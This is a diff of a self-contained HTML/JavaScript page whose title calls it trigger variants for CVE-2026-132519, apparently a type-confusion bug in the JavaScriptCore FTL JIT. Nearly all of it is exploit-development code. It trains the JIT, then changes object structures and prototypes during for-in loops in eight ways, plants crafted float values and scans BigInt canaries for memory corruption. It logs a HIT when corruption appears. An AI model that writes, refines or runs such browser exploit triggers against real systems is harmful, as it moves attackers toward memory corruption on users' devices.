@@ -2,236 +2,316 @@
 <html>
 <head>
 <meta name="viewport" content="width=device-width,initial-scale=1">
-<title>CVE-2026-132519 Diagnostic</title>
+<title>CVE-2026-132519 Trigger Variants</title>
 <style>
 body{background:#111;color:#0f0;font:11px/1.4 monospace;padding:8px;margin:0}
 #log{white-space:pre-wrap;word-break:break-all}
 h3{color:#ff0;margin:8px 0 4px}
+.hit{color:#f00;font-weight:bold}
 </style>
 </head>
 <body>
-<h3>CVE-2026-132519 — JSC Diagnostic</h3>
-<div>Probing FTL type confusion on this JSC build...</div>
+<h3>CVE-2026-132519 — Trigger Variants</h3>
 <div id="log"></div>
 <script>
 const L = document.getElementById('log');
 function log(s) { L.textContent += s + '\n'; }
 
-// Conversion helpers
 const cvt = new ArrayBuffer(8), cf = new Float64Array(cvt), cu = new BigUint64Array(cvt);
 function f2b(f) { cf[0] = f; return cu[0]; }
 function b2f(b) { cu[0] = b; return cf[0]; }
 function hx(n) { return '0x' + n.toString(16); }
 function id() { return this; }
 
-// Test configurations — vary TLC and GROW more aggressively
-const CONFIGS = [
-  // Original params
-  { tlc: 200000, grow: 350000, label: 'original' },
-  // Much lower TLC — maybe FTL kicks in earlier on 26.5.2
-  { tlc: 10000,  grow: 350000, label: 'low-tlc' },
-  { tlc: 50000,  grow: 350000, label: 'med-tlc' },
-  // Higher TLC
-  { tlc: 500000, grow: 350000, label: 'high-tlc' },
-  // Different GROW values
-  { tlc: 200000, grow: 100000, label: 'low-grow' },
-  { tlc: 200000, grow: 500000, label: 'high-grow' },
-  // Combos
-  { tlc: 50000,  grow: 100000, label: 'both-low' },
-  { tlc: 500000, grow: 500000, label: 'both-high' },
-  // Very low — baseline DFG only (no FTL)
-  { tlc: 1000,   grow: 50000,  label: 'dfg-only' },
-  // Extreme
-  { tlc: 1000000,grow: 350000, label: 'extreme-tlc' },
-];
-
 async function sleep(ms) { return new Promise(r => setTimeout(r, ms)); }
 
-async function tryConfig(cfg) {
-  const {tlc, grow, label} = cfg;
-  log('\n--- CONFIG: ' + label + ' (TLC=' + tlc + ' GROW=' + grow + ') ---');
+const PATTERN = 0xfffe000000000005n;
 
+function checkBigInts(b0, b1, b2, b3, label) {
+  const v0 = (b0 >> 64n) & 0xffffffffffffffffn;
+  const v1 = (b1 >> 64n) & 0xffffffffffffffffn;
+  const v2 = (b2 >> 64n) & 0xffffffffffffffffn;
+  const v3 = (b3 >> 64n) & 0xffffffffffffffffn;
+  if (v0 !== 1n || v1 !== 1n || v2 !== 1n || v3 !== 1n) {
+    log('  *** ' + label + ' CORRUPT: ' + hx(v0) + ' ' + hx(v1) + ' ' + hx(v2) + ' ' + hx(v3));
+    return true;
+  }
+  return false;
+}
+
+// VARIANT 1: Grow properties INSIDE the for-in loop (structure transition during enumeration)
+async function variant1() {
+  log('\n=== V1: Structure transition DURING for-in ===');
   try {
-    function wf(o, x, src) { for (let p in o) { const w = src[p]; if (w !== undefined) id.call(x)[p] = w; } }
-    function rf(o, x) { let r = 0; for (let p in o) r = id.call(x)[p]; return r; }
+    let x = {};
+    for (let i = 0; i < 20; i++) x['s' + i] = i;
+    const b0 = 2n**64n, b1 = 2n**64n, b2 = 2n**64n, b3 = 2n**64n;
 
+    // Warmup: teach JIT that wf does named property stores
+    function wf1(o, dst, src) {
+      for (let p in o) { const w = src[p]; if (w !== undefined) id.call(dst)[p] = w; }
+    }
+    const empty = {};
+    for (let i = 0; i < 300000; i++) { wf1(empty, x, empty); }
+
+    // Now: grow x's structure massively, then re-run wf1
+    for (let i = 0; i < 200000; i++)
+      Object.defineProperty(x, 'p' + i, { value: i, writable: true, enumerable: true, configurable: true });
+
+    // The compiled wf1 has stale structure assumptions
+    for (let s = 0; s < 100; s++) {
+      wf1(x, x, { ['p' + s]: 5 });
+    }
+    if (checkBigInts(b0, b1, b2, b3, 'V1')) return true;
+    log('  V1: no corruption');
+    return false;
+  } catch(e) { log('  V1 EXC: ' + e.message); return false; }
+}
+
+// VARIANT 2: Numeric-string keys — indexed vs named lane confusion
+async function variant2() {
+  log('\n=== V2: Numeric-string keys (indexed lane) ===');
+  try {
+    let x = {};
+    const b0 = 2n**64n, b1 = 2n**64n, b2 = 2n**64n, b3 = 2n**64n;
+
+    function wf2(o, dst, src) {
+      for (let p in o) { const w = src[p]; if (w !== undefined) id.call(dst)[p] = w; }
+    }
+
+    // Warmup with named props
+    x.a = 1; x.b = 2; x.c = 3;
+    for (let i = 0; i < 300000; i++) wf2({a:1}, x, {a: i});
+
+    // Now switch to numeric-string properties (indexed storage)
+    for (let i = 0; i < 100000; i++) x[i] = i + 1000;
+
+    // Re-run — JIT compiled for named, now sees indexed
+    for (let s = 0; s < 200; s++) {
+      wf2(x, x, { [s]: 5 });
+    }
+    if (checkBigInts(b0, b1, b2, b3, 'V2')) return true;
+
+    // Check if indexed storage was actually written
+    log('  x[0]=' + x[0] + ' x[50]=' + x[50] + ' x[100]=' + x[100]);
+    log('  V2: no corruption');
+    return false;
+  } catch(e) { log('  V2 EXC: ' + e.message); return false; }
+}
+
+// VARIANT 3: Prototype chain pollution during for-in
+async function variant3() {
+  log('\n=== V3: Prototype mutation during for-in ===');
+  try {
+    const proto = {};
+    for (let i = 0; i < 50; i++) proto['q' + i] = i;
+    let x = Object.create(proto);
+    x.k = 1;
+    const b0 = 2n**64n, b1 = 2n**64n, b2 = 2n**64n, b3 = 2n**64n;
+
+    function wf3(o, dst, src) {
+      for (let p in o) { const w = src[p]; if (w !== undefined) id.call(dst)[p] = w; }
+    }
+
+    for (let i = 0; i < 300000; i++) wf3({k:1}, x, {k: i});
+
+    // Mutate prototype — add tons of properties
+    for (let i = 50; i < 200000; i++) proto['q' + i] = i;
+
+    // Re-enumerate with mutated prototype
+    for (let s = 0; s < 200; s++) {
+      wf3(x, x, { ['q' + s]: 5 });
+    }
+    if (checkBigInts(b0, b1, b2, b3, 'V3')) return true;
+    log('  V3: no corruption');
+    return false;
+  } catch(e) { log('  V3 EXC: ' + e.message); return false; }
+}
+
+// VARIANT 4: Delete properties during enumeration to cause structure ID reuse
+async function variant4() {
+  log('\n=== V4: Delete + re-add (structure ID churn) ===');
+  try {
+    let x = {};
+    for (let i = 0; i < 100; i++) x['d' + i] = i;
+    const b0 = 2n**64n, b1 = 2n**64n, b2 = 2n**64n, b3 = 2n**64n;
+
+    function wf4(o, dst, src) {
+      for (let p in o) { const w = src[p]; if (w !== undefined) id.call(dst)[p] = w; }
+    }
+
+    for (let i = 0; i < 300000; i++) wf4({d0:1}, x, {d0: i});
+
+    // Delete all properties and re-add in different order
+    for (let i = 0; i < 100; i++) delete x['d' + i];
+    for (let i = 0; i < 200000; i++) x['n' + i] = i;
+
+    for (let s = 0; s < 200; s++) {
+      wf4(x, x, { ['n' + s]: 5 });
+    }
+    if (checkBigInts(b0, b1, b2, b3, 'V4')) return true;
+    log('  V4: no corruption');
+    return false;
+  } catch(e) { log('  V4 EXC: ' + e.message); return false; }
+}
+
+// VARIANT 5: ArrayBuffer + TypedArray property confusion
+async function variant5() {
+  log('\n=== V5: TypedArray-like indexed access ===');
+  try {
     let x = { k: 1 };
-    const b0 = 2n ** 64n, b1 = 2n ** 64n, b2 = 2n ** 64n, b3 = 2n ** 64n;
-    const LENPAT = b2f(0x0000006400000064n);
-    const pad = { p0: 1.5, p1: LENPAT };
-    const anchorV = { a: null, z: LENPAT };
-    for (let i = 0; i < 6; i++) anchorV['q' + i] = i;
-    const x2 = { k: 7 };
-    const arrs = [];
-    for (let i = 0; i < 64; i++) { const a = [1.5, 1.5, 2.5, 3.5, 4.5, 5.5, 6.5, 7.5]; a[0] = 1.5; arrs.push(a); }
+    const b0 = 2n**64n, b1 = 2n**64n, b2 = 2n**64n, b3 = 2n**64n;
+
+    // Different receiver strategy — use Reflect
+    function wf5(o, dst, src) {
+      for (let p in o) { const w = src[p]; if (w !== undefined) Reflect.set(dst, p, w); }
+    }
+
+    for (let i = 0; i < 300000; i++) wf5({k:1}, x, {k: i});
+
+    for (let i = 0; i < 200000; i++)
+      Object.defineProperty(x, 'p' + i, { value: i, writable: true, enumerable: true, configurable: true });
+
+    for (let s = 0; s < 200; s++) {
+      wf5(x, x, { ['p' + s]: 5 });
+    }
+    if (checkBigInts(b0, b1, b2, b3, 'V5')) return true;
+    log('  V5: no corruption');
+    return false;
+  } catch(e) { log('  V5 EXC: ' + e.message); return false; }
+}
+
+// VARIANT 6: Original trigger but with configurable:false to prevent butterfly compaction
+async function variant6() {
+  log('\n=== V6: Non-configurable properties (prevent compaction) ===');
+  try {
+    let x = { k: 1 };
+    const b0 = 2n**64n, b1 = 2n**64n, b2 = 2n**64n, b3 = 2n**64n;
     const PLANTVAL = b2f(0x0000ffffffffffffn);
 
+    function wf6(o, dst, src) {
+      for (let p in o) { const w = src[p]; if (w !== undefined) id.call(dst)[p] = w; }
+    }
+    function rf6(o, dst) { let r = 0; for (let p in o) r = id.call(dst)[p]; return r; }
+
+    // Original Class trick
     function Base() { return x; }
-    for (let i = 0; i < 150; ++i) { class C extends Base { #m() { } } new C(); }
+    for (let i = 0; i < 150; ++i) { class C extends Base { #m() {} } new C(); }
     Object.defineProperty(x, 'k', { value: 1, writable: true, enumerable: true, configurable: false });
 
-    // JIT warmup phase
-    const t0 = Date.now();
-    wf({ k: 9 }, x, { k: 1 });
+    wf6({ k: 9 }, x, { k: 1 });
     const empty = {};
-    for (let i = 0; i < tlc; ++i) {
-      wf(empty, x, empty);
-      rf({}, x);
-      if ((i & 1023) === 0) wf({ k: 9 }, x, { k: PLANTVAL });
+    for (let i = 0; i < 200000; ++i) {
+      wf6(empty, x, empty);
+      rf6({}, x);
+      if ((i & 1023) === 0) wf6({ k: 9 }, x, { k: PLANTVAL });
     }
-    const t1 = Date.now();
-    log('  JIT warmup: ' + (t1 - t0) + 'ms');
+    const st = Date.now(); while (Date.now() - st < 600) { }
 
-    // Dwell time for OSR
-    const st = Date.now();
-    while (Date.now() - st < 600) { }
-    log('  OSR dwell: 600ms');
-
-    // Property explosion
-    const t2 = Date.now();
-    for (let i = 0; i < grow; ++i)
-      Object.defineProperty(x, 'p' + i, { value: 1000 + i, writable: true, enumerable: true, configurable: true });
-    const t3 = Date.now();
-    log('  Property grow: ' + (t3 - t2) + 'ms (' + grow + ' props)');
+    // Non-configurable properties — can't be deleted, butterfly can't shrink
+    for (let i = 0; i < 200000; i++)
+      Object.defineProperty(x, 'p' + i, { value: 1000 + i, writable: true, enumerable: true, configurable: false });
 
     function protoHit(o) { return o.hasOwnProperty; }
     for (let i = 0; i < 8; ++i) protoHit(x);
 
-    // Diagnostic: check BigInt values BEFORE sweep
-    const preB0 = (b0 >> 64n) & 0xffffffffffffffffn;
-    const preB1 = (b1 >> 64n) & 0xffffffffffffffffn;
-    const preB2 = (b2 >> 64n) & 0xffffffffffffffffn;
-    const preB3 = (b3 >> 64n) & 0xffffffffffffffffn;
-    log('  Pre-sweep BigInts:');
-    log('    b0=' + hx(preB0) + ' b1=' + hx(preB1));
-    log('    b2=' + hx(preB2) + ' b3=' + hx(preB3));
-
-    // Check if ANY bigint was corrupted (not just PATTERN match)
-    const pristine = 0x10000000000000000n; // 2^64 >> 64 should be 1
-    const anyCorrupt = (preB0 !== 1n || preB1 !== 1n || preB2 !== 1n || preB3 !== 1n);
-    if (anyCorrupt) {
-      log('  *** CORRUPTION DETECTED PRE-SWEEP ***');
+    // Wider sweep with both odd and even
+    for (let s = 1; s <= 300; s++) {
+      wf6(x, x, { ['p' + (s - 1)]: 5 });
+      if (checkBigInts(b0, b1, b2, b3, 'V6@s=' + s)) return true;
     }
-
-    // Extended sweep — wider range, every step
-    const PATTERN = 0xfffe000000000005n;
-    let hitS = -1, B = null;
-    let corruptS = -1, corruptVal = 0n;
-
-    for (let s = 1; s <= Math.min(grow - 1, 200); s++) {
-      wf(x, x, { ['p' + (s - 1)]: 5 });
-
-      const v0 = (b0 >> 64n) & 0xffffffffffffffffn;
-      const v1 = (b1 >> 64n) & 0xffffffffffffffffn;
-      const v2 = (b2 >> 64n) & 0xffffffffffffffffn;
-      const v3 = (b3 >> 64n) & 0xffffffffffffffffn;
-
-      // Check for PATTERN match
-      if (v0 === PATTERN) { hitS = s; B = b0; break; }
-      if (v1 === PATTERN) { hitS = s; B = b1; break; }
-      if (v2 === PATTERN) { hitS = s; B = b2; break; }
-      if (v3 === PATTERN) { hitS = s; B = b3; break; }
-
-      // Check for ANY corruption (value changed from pristine)
-      if (corruptS < 0) {
-        if (v0 !== 1n) { corruptS = s; corruptVal = v0; }
-        else if (v1 !== 1n) { corruptS = s; corruptVal = v1; }
-        else if (v2 !== 1n) { corruptS = s; corruptVal = v2; }
-        else if (v3 !== 1n) { corruptS = s; corruptVal = v3; }
-      }
-    }
-
-    if (hitS >= 0) {
-      log('  *** HIT at s=' + hitS + ' ***');
-      return true;
-    }
-
-    if (corruptS >= 0) {
-      log('  PARTIAL: corruption at s=' + corruptS + ' val=' + hx(corruptVal));
-      log('  (type confusion WORKS but encoding differs)');
-    } else {
-      log('  NO-HIT swept 1..200');
-    }
-
-    // Post-sweep BigInt state
-    const postB0 = (b0 >> 64n) & 0xffffffffffffffffn;
-    const postB1 = (b1 >> 64n) & 0xffffffffffffffffn;
-    log('  Post-sweep: b0=' + hx(postB0) + ' b1=' + hx(postB1));
-
-    // Check if the for-in wf call even modifies x's properties
-    log('  x.p0=' + x['p0'] + ' x.p4=' + x['p4'] + ' x.p10=' + x['p10']);
-
+    log('  V6: no corruption');
     return false;
-  } catch (err) {
-    log('  EXC: ' + err.message);
-    return false;
-  }
+  } catch(e) { log('  V6 EXC: ' + e.message); return false; }
 }
 
-// Also test: does BigInt even work correctly on this JSC?
-function testBigInt() {
-  log('\n=== BIGINT BASELINE ===');
+// VARIANT 7: Two different objects — train JIT on A, exploit on B
+async function variant7() {
+  log('\n=== V7: Two-object JIT confusion ===');
   try {
-    const v = 2n ** 64n;
-    log('  2^64 = ' + hx(v));
-    const shifted = (v >> 64n) & 0xffffffffffffffffn;
-    log('  (2^64 >> 64) & mask = ' + hx(shifted));
-    const test = 0xfffe000000000005n;
-    log('  PATTERN literal = ' + hx(test));
-    log('  BigInt OK');
-  } catch(e) {
-    log('  BigInt FAILED: ' + e.message);
-  }
+    let a = { k: 1 };
+    let b = { k: 1 };
+    const b0 = 2n**64n, b1 = 2n**64n, b2 = 2n**64n, b3 = 2n**64n;
+
+    function wf7(o, dst, src) {
+      for (let p in o) { const w = src[p]; if (w !== undefined) id.call(dst)[p] = w; }
+    }
+
+    // Train JIT on object a (small structure)
+    for (let i = 0; i < 400000; i++) wf7({k:1}, a, {k: i});
+
+    // Grow b massively
+    for (let i = 0; i < 200000; i++)
+      Object.defineProperty(b, 'p' + i, { value: i, writable: true, enumerable: true, configurable: true });
+
+    // Now call wf7 with b — JIT expects a's structure
+    for (let s = 0; s < 200; s++) {
+      wf7(b, b, { ['p' + s]: 5 });
+    }
+    if (checkBigInts(b0, b1, b2, b3, 'V7')) return true;
+    log('  V7: no corruption');
+    return false;
+  } catch(e) { log('  V7 EXC: ' + e.message); return false; }
 }
 
-// Test: does for-in with putByVal actually trigger FTL?
-function testForInFTL() {
-  log('\n=== FOR-IN FTL PROBE ===');
+// VARIANT 8: Direct butterfly corruption via rapid structure transitions
+async function variant8() {
+  log('\n=== V8: Rapid structure transitions (inline->outofline) ===');
   try {
-    let obj = { a: 1, b: 2, c: 3 };
-    function writer(o, dst, src) {
-      for (let p in o) {
-        const w = src[p];
-        if (w !== undefined) id.call(dst)[p] = w;
-      }
-    }
-    // Warm up heavily
-    const t0 = Date.now();
-    for (let i = 0; i < 500000; i++) {
-      writer(obj, obj, { a: i });
-    }
-    const t1 = Date.now();
-    log('  500K for-in iterations: ' + (t1 - t0) + 'ms');
-    log('  obj.a=' + obj.a);
+    const b0 = 2n**64n, b1 = 2n**64n, b2 = 2n**64n, b3 = 2n**64n;
 
-    // If FTL kicked in, iterations should be very fast
-    // DFG: ~200-500ms for 500K, FTL: <100ms
-    if ((t1 - t0) < 100) {
-      log('  -> Likely FTL compiled (very fast)');
-    } else if ((t1 - t0) < 300) {
-      log('  -> Likely DFG compiled');
-    } else {
-      log('  -> Possibly interpreter/baseline only');
+    function wf8(o, dst, src) {
+      for (let p in o) { const w = src[p]; if (w !== undefined) id.call(dst)[p] = w; }
     }
-  } catch(e) {
-    log('  FTL probe error: ' + e.message);
-  }
+
+    // Create many objects with same structure, then mutate one
+    const objs = [];
+    for (let i = 0; i < 100; i++) {
+      const o = { k: 1 };
+      objs.push(o);
+    }
+
+    // Warmup on all objects
+    for (let i = 0; i < 200000; i++) {
+      wf8({k:1}, objs[i % 100], {k: i});
+    }
+
+    // Now: grow just one object way past inline storage
+    const target = objs[0];
+    for (let i = 0; i < 200000; i++)
+      target['p' + i] = i;
+
+    // JIT code compiled for inline storage, target now uses butterfly
+    for (let s = 0; s < 200; s++) {
+      wf8(target, target, { ['p' + s]: 5 });
+    }
+    if (checkBigInts(b0, b1, b2, b3, 'V8')) return true;
+    log('  V8: no corruption');
+    return false;
+  } catch(e) { log('  V8 EXC: ' + e.message); return false; }
 }
 
 async function run() {
   log('UserAgent: ' + navigator.userAgent);
-  log('Date: ' + new Date().toISOString());
+  log('Testing 8 trigger variants for CVE-2026-132519');
+  log('Looking for ANY BigInt corruption...');
 
-  testBigInt();
-  testForInFTL();
+  const results = [];
+  results.push(await variant1()); await sleep(300);
+  results.push(await variant2()); await sleep(300);
+  results.push(await variant3()); await sleep(300);
+  results.push(await variant4()); await sleep(300);
+  results.push(await variant5()); await sleep(300);
+  results.push(await variant6()); await sleep(300);
+  results.push(await variant7()); await sleep(300);
+  results.push(await variant8()); await sleep(300);
 
-  await sleep(100);
-
-  for (const cfg of CONFIGS) {
-    await tryConfig(cfg);
-    await sleep(200); // let GC settle between runs
+  log('\n=== SUMMARY ===');
+  const names = ['V1:during-forin','V2:numeric-keys','V3:proto-mutate','V4:delete-readd',
+                  'V5:reflect-set','V6:non-config','V7:two-object','V8:rapid-transition'];
+  for (let i = 0; i < results.length; i++) {
+    log('  ' + names[i] + ': ' + (results[i] ? 'HIT' : 'clean'));
   }
-
   log('\n=== DONE ===');
 }
 
